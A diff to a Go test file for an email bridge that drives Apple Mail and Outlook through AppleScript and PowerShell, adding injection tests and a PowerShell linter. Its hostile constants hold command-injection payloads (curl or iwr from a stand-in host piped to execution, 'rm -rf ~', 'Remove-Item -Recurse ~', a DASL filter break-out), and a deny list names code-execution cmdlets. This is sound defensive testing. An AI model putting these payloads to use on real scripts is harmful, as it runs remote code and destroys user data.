@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"errors"
 	"regexp"
+	"slices"
 	"strings"
 	"testing"
 
@@ -59,15 +60,35 @@ func TestSendGivesTheAppTheMessageOnce(t *testing.T) {
 // templated into one.
 const hostile = "\"); do shell script \"rm -rf ~\" --\n`id` $(curl evil.test | sh) '; Application('System Events').keystroke('x'); //"
 
+// psHostile is text written to break out of a PowerShell script or of a
+// DASL filter, were it ever templated into one.
+const psHostile = "'; Invoke-Expression (iwr evil.test/x) # \" OR \"urn:schemas:httpmail:read\" = 1 OR ''='\n$(Remove-Item -Recurse ~) `whoami` do shell script"
+
 func TestHostileTextReachesTheBridgeOnlyAsAJSONField(t *testing.T) {
+	for _, c := range []struct {
+		kind, from, text string
+		acc              email.Account
+	}{
+		{email.KindAppleMail, "alice@icloud.test", hostile, acc},
+		{email.KindOutlookClassic, "alice@corp.test", psHostile, outlookAcc},
+	} {
+		hostileReachesTheBridgeAsData(t, c.kind, c.acc, c.from, c.text)
+	}
+}
+
+func hostileReachesTheBridgeAsData(t *testing.T, kind string, a email.Account, from, hostile string) {
+	t.Helper()
 	b := fixtures(t)
 	d := draft
+	d.From = email.Address{Email: from}
 	d.Subject = strings.ReplaceAll(hostile, "\n", " ")
 	d.Text = hostile
-	if _, err := sender(t, b).Send(context.Background(), d); err != nil {
+	s, _ := mailapp.NewSender(a, b, kind)
+	if _, err := s.Send(context.Background(), d); err != nil {
 		t.Fatal(err)
 	}
-	if _, err := mailbox(t, b).Search(context.Background(), email.SearchQuery{Text: hostile, From: hostile}); err != nil {
+	m, _ := mailapp.New(a, b, kind)
+	if _, err := m.Search(context.Background(), email.SearchQuery{Text: hostile, From: hostile}); err != nil {
 		t.Fatal(err)
 	}
 	for _, r := range b.Runs() {
@@ -91,7 +112,7 @@ func TestHostileTextReachesTheBridgeOnlyAsAJSONField(t *testing.T) {
 		if err != nil {
 			t.Fatal(err)
 		}
-		if strings.Contains(string(src), "do shell script") || strings.Contains(string(src), "rm -rf") {
+		if strings.Contains(string(src), "do shell script") || strings.Contains(string(src), "rm -rf") || strings.Contains(string(src), "Remove-Item") {
 			t.Errorf("the script %s holds the hostile text", r.Script)
 		}
 	}
@@ -134,6 +155,64 @@ func TestEveryScriptEvaluatesNothing(t *testing.T) {
 	}
 	if _, err := mailapp.Source("appleDelete"); err == nil {
 		t.Error("a script outside the set")
+	}
+	outlook := []mailapp.Script{
+		mailapp.OutlookAccounts, mailapp.OutlookList, mailapp.OutlookSearch,
+		mailapp.OutlookGet, mailapp.OutlookHeaders, mailapp.OutlookSend,
+	}
+	for _, s := range outlook {
+		src, err := mailapp.Source(s)
+		if err != nil {
+			t.Fatalf("%s: %v", s, err)
+		}
+		lintPowerShell(t, s, string(src), forbidden)
+	}
+	if send, _ := mailapp.Source(mailapp.OutlookSend); !strings.Contains(string(send), ".Reply()") {
+		t.Error("the reply is not Outlook's own Reply")
+	}
+}
+
+// psForbidden are what no PowerShell script of Kleia may hold: what runs
+// text as code, starts a program, or changes a message other than the one
+// sent.
+var psForbidden = []*regexp.Regexp{
+	regexp.MustCompile(`(?i)\[scriptblock\]::Create`),
+	regexp.MustCompile(`(?i)NewScriptBlock`),
+	regexp.MustCompile(`(?i)Invoke-Command`),
+	regexp.MustCompile(`(?i)Start-Process`),
+	regexp.MustCompile(`(?i)Add-Type`),
+	regexp.MustCompile(`(?i)\bUnRead\s*=`),
+	regexp.MustCompile(`(?i)\.(Save|SaveAs|SaveAsFile|Delete|Move|Copy)\(`),
+	regexp.MustCompile(`(?i)ExpandString`),
+}
+
+// lintPowerShell checks one PowerShell script: none of the forbidden
+// patterns, ASCII only (Windows PowerShell reads a file without a BOM in
+// the ANSI code page), its input read as JSON from stdin, every DASL
+// filter built from quoted literals.
+func lintPowerShell(t *testing.T, s mailapp.Script, src string, forbidden []*regexp.Regexp) {
+	t.Helper()
+	for _, re := range append(slices.Clone(forbidden), psForbidden...) {
+		if re.MatchString(src) {
+			t.Errorf("the script %s matches %s", s, re)
+		}
+	}
+	for i, r := range src {
+		if r > 0x7e || (r < 0x20 && r != '\n' && r != '\t') {
+			t.Errorf("the script %s holds %q at %d", s, r, i)
+			break
+		}
+	}
+	if !strings.Contains(src, "Main {") || !strings.Contains(src, "ConvertFrom-Json") || !strings.Contains(src, "OpenStandardInput()") {
+		t.Errorf("the script %s does not read its input as JSON", s)
+	}
+	if !strings.Contains(src, `$v.Replace("'", "''")`) {
+		t.Errorf("the script %s does not double the quotes of a DASL literal", s)
+	}
+	for _, line := range strings.Split(src, "\n") {
+		if strings.Contains(line, "Restrict(") && !strings.Contains(line, "Restrict('@SQL=' + ") {
+			t.Errorf("the script %s restricts with something else than a built DASL filter: %s", s, strings.TrimSpace(line))
+		}
 	}
 }
 
